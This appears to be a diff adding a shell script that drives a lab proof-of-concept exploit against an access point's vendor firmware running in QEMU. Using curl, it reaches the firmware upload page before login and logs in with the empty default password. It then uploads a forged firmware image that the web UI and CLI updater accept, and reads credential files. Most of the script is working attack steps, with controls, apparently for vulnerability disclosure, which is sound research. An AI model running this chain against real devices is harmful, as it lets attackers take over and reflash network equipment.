@@ -1,0 +1,94 @@
+#!/bin/sh
+# Guest-side driver of this PoC run (lab only; started by /lab/prepare before the vendor /init).
+# Everything it drives is vendor code: lighttpd + /usr/sbin/sxcgi (web UI) and /usr/sbin/sxfirmparse
+# (CLI updater used by self_firmup.sh).  The only lab substitutions are the stand-in /proc/mtd
+# (QEMU virt has no NAND flash) and the test images in /lab/poc.
+# All output goes to the diagnostics port (guest.log) and is copied to the serial console.
+export PATH=/usr/sbin:/usr/bin:/sbin:/bin
+LD=/lab/ld-linux-aarch64.so.1
+U=http://127.0.0.1
+html() {   # html <file> : the lines of an sxcgi answer that matter for the firmware parser
+  sed -e 's/<[^>]*>/\n/g' "$1" | grep -iE 'firm|machine|version|extension|hdrlen|data length|data blocks|illegal|address|brocken|lack|error|update|upload|login|auth' | grep -v '^[[:space:]]*$' | head -12
+}
+{
+i=0
+while [ "$i" -lt 120 ]; do
+  sleep 3
+  i=$((i+1))
+  [ "$(cat /tmp/boot_progress 2>/dev/null)" = "10" ] && break
+done
+echo "[poc] boot_progress=$(cat /tmp/boot_progress 2>/dev/null) uptime=$(cut -d' ' -f1 /proc/uptime)"
+/bin/busybox netstat -lnt 2>/dev/null | grep ':80 ' || echo "[poc] nothing listening on :80"
+$LD --library-path /lab /lab/busybox insmod /lab/mtd.ko
+echo "[poc] insmod mtd.ko exit=$?"
+if [ -e /proc/mtd ]; then
+  mount -o bind /lab/mtd /proc/mtd && echo "[poc] /proc/mtd stand-in bind-mounted (QEMU virt has no NAND)"
+else
+  echo "[poc] /proc/mtd not available"
+fi
+cat /proc/mtd
+sha256sum /lab/poc/forged.bin /lab/poc/badsum.bin
+
+echo "[poc] --- 1. GET /login.htm"
+curl -s -m 90 -o /tmp/poc_1.html -D /tmp/poc_1.hdr "$U/login.htm?lang=eng"
+echo "[poc] curl exit=$?"; head -1 /tmp/poc_1.hdr; grep -c 'LOGIN_PASSWORD' /tmp/poc_1.html
+
+echo "[poc] --- 2. GET /private/mainte/firm_up_main.htm BEFORE any login"
+curl -s -m 90 -o /tmp/poc_2.html -D /tmp/poc_2.hdr "$U/private/mainte/firm_up_main.htm?lang=eng"
+echo "[poc] curl exit=$?"; head -1 /tmp/poc_2.hdr; grep -c 'fileupload' /tmp/poc_2.html; html /tmp/poc_2.html | head -3
+
+echo "[poc] --- 3. control: POST /index.htm with a WRONG password, before any successful login"
+curl -s -m 90 -o /tmp/poc_3.html -D /tmp/poc_3.hdr -d 'LOGIN_PASSWORD=not-the-default&LANG=eng' "$U/index.htm?lang=eng"
+echo "[poc] curl exit=$?"; head -1 /tmp/poc_3.hdr; grep -c 'fileupload\|menu.htm' /tmp/poc_3.html; html /tmp/poc_3.html | head -4
+
+echo "[poc] --- 4. POST /index.htm  LOGIN_PASSWORD=<empty>  (default ROOT_PASSWORD is empty)"
+curl -s -m 90 -c /tmp/poc.cjar -b /tmp/poc.cjar -o /tmp/poc_4.html -D /tmp/poc_4.hdr \
+     -d 'LOGIN_PASSWORD=&LANG=eng' "$U/index.htm?lang=eng"
+echo "[poc] curl exit=$?"; tr -d '\r' < /tmp/poc_4.hdr | grep -iE '^HTTP|Location|Set-Cookie'
+grep -c 'menu.htm' /tmp/poc_4.html; echo "cookie jar lines: $(grep -vc '^#' /tmp/poc.cjar 2>/dev/null)"
+
+echo "[poc] --- 5. GET /private/mainte/firm_up_main.htm AFTER the empty-password login"
+curl -s -m 90 -c /tmp/poc.cjar -b /tmp/poc.cjar -o /tmp/poc_5.html -D /tmp/poc_5.hdr "$U/private/mainte/firm_up_main.htm?lang=eng"
+echo "[poc] curl exit=$?"; head -1 /tmp/poc_5.hdr; grep -c 'fileupload' /tmp/poc_5.html
+
+echo "[poc] --- 6. POST /private/mainte/upload_main.htm  multipart field fileupload = forged.bin"
+t0=$(cut -d. -f1 /proc/uptime)
+curl -s -m 900 -c /tmp/poc.cjar -b /tmp/poc.cjar -o /tmp/poc_6.html -D /tmp/poc_6.hdr \
+     -F 'fileupload=@/lab/poc/forged.bin;filename=AP-703W6_Em.bin' "$U/private/mainte/upload_main.htm?lang=eng"
+echo "[poc] curl exit=$? after $(( $(cut -d. -f1 /proc/uptime) - t0 )) s"
+tr -d '\r' < /tmp/poc_6.hdr | grep -iE '^HTTP|Content-Length'
+html /tmp/poc_6.html
+echo "[poc] staged by sxcgi:"; ls -l /tmp/firmware/ 2>&1
+grep -a -o 'U-Boot B09-19 POC[ -~]*' /tmp/firmware/0:APPSBL 2>&1 | head -1
+sha256sum /tmp/firmware/0:APPSBL /tmp/firmware/rootfs /tmp/firmware/0:WIFIFW 2>&1
+
+echo "[poc] --- 7. CLI updater, control: badsum.bin (forged image, one data byte changed, sum16 NOT fixed)"
+t0=$(cut -d. -f1 /proc/uptime)
+sxfirmparse -f /lab/poc/badsum.bin -d /tmp/fw_bad -c parse; echo "[poc] sxfirmparse exit=$? after $(( $(cut -d. -f1 /proc/uptime) - t0 )) s"
+ls -ld /tmp/fw_bad 2>&1
+
+echo "[poc] --- 8. CLI updater (the path used by self_firmup.sh): forged.bin"
+sxfirmparse -f /lab/poc/forged.bin -c info; echo "[poc] info exit=$?"
+t0=$(cut -d. -f1 /proc/uptime)
+sxfirmparse -f /lab/poc/forged.bin -d /tmp/fw_cli -c parse; echo "[poc] parse exit=$? after $(( $(cut -d. -f1 /proc/uptime) - t0 )) s"
+ls -l /tmp/fw_cli 2>&1
+grep -a -o 'U-Boot B09-19 POC[ -~]*' /tmp/fw_cli/0:APPSBL 2>&1 | head -1
+
+echo "[poc] --- 9. default credentials as running in the guest"
+grep -n '^root::' /etc/shadow 2>&1
+grep -n '^ROOT_PASSWORD=' /etc/default/AP-703W6_Em_default.conf 2>&1
+/bin/busybox netstat -lnt 2>/dev/null | grep -E ':(22|23|80) ' | awk '{print $4, $NF}'
+
+# clean staging area and management address for the LAN-side run by the host driver (run_poc.sh)
+rm -rf /tmp/firmware /tmp/fw_cli /tmp/poc_*.html
+if [ -d /sys/class/net/br-lan ]; then ip addr add 10.0.2.15/24 dev br-lan 2>/dev/null; else ip addr add 10.0.2.15/24 dev eth0 2>/dev/null; fi
+ip -4 addr show 2>/dev/null | grep inet
+echo "[poc] in-guest PoC finished; LAN-side window 100 s, then reboot"
+sleep 100
+echo "[poc] reboot -> procd shutdown -> /etc/init.d/firmware stop"
+ls -l /tmp/firmware/ 2>&1
+reboot
+} 2>&1 | while IFS= read -r line; do
+  printf '%s\n' "$line"
+  printf '%s\n' "$line" > /dev/console
+done
